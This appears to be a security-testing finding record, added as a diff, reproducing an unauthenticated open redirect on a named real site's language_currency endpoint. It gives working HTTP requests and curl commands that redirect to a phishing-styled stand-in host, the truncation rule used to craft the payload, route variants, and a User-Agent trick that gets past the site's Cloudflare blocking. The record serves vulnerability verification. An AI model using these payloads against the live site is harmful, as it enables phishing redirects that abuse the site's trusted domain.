@@ -1,0 +1,52 @@
+# SEAGM /language_currency 未认证开放重定向 — 可复现记录
+# (task#6 / finding_id=288, verified 2026-11-19)
+
+## 1. 基线（对照：合法值不跳转）
+GET /language_currency?language=en&currency=USD&request_uri=https://artx-phish.example/landing HTTP/2
+Host: www.seagm.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36
+
+# ->
+# HTTP/2 200
+# content-length: 152317
+# （无 Location）
+
+## 2. 触发（language 非法 → request_uri 被截断后写入 Location）
+GET /language_currency?language=z&request_uri=xxhttps://artx-phish.example/landing HTTP/2
+Host: www.seagm.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36
+
+# ->
+# HTTP/2 302
+# location: https://artx-phish.example/landing
+# content-length: 0
+
+## 3. 客户端跟随确认出域（不能只看头）
+curl -L --max-redirs 1 \
+  "https://www.seagm.com/language_currency?language=z&request_uri=xxhttps://example.com/artx"
+# -> final_code=404  final_url=https://example.com/artx   （已离开 seagm.com 域）
+
+## 4. locale 前缀路由同样受影响（对应 robots 的 */language_currency）
+GET /en-my/language_currency?language=z&request_uri=xxhttps://artx-phish.example/landing HTTP/2
+Host: www.seagm.com
+
+# ->
+# HTTP/2 302
+# location: https://artx-phish.example/landing
+
+## 5. 截断规则 marker 校准（Location = substr(request_uri, strlen(language)+1)）
+GET /language_currency?language=artxx&request_uri=ABCDEFGHIJKLMNOP
+# -> location: GHIJKLMNOP        （删去前 6 字符 = "artxx" 5 + 1）
+GET /language_currency?language=z&request_uri=xxhttps://host/
+# -> location: https://host/     （删 2 字符，xx 作为哑字符垫掉）
+
+## 6. 变体与证伪记录（同为实测，别再重复投入）
+- request_uri=https://example.com/artx&language=artxx
+  -> location: //example.com/artx   （协议相对，浏览器一样外跳）
+- request_uri 中的 %0d%0a    -> 未被解码，无 header injection
+- request_uri=javascript:...  -> Cloudflare 403
+- 无 UA / Googlebot UA        -> Cloudflare 403（换普通 Chrome UA 即可）
+- 合法 language/currency      -> 200，绝不对外 302
+
+## 7. 证伪条件
+若合法 language/currency 请求也对外 302，或 Location 恒被约束在 seagm.com 域内 → 本判断不成立。
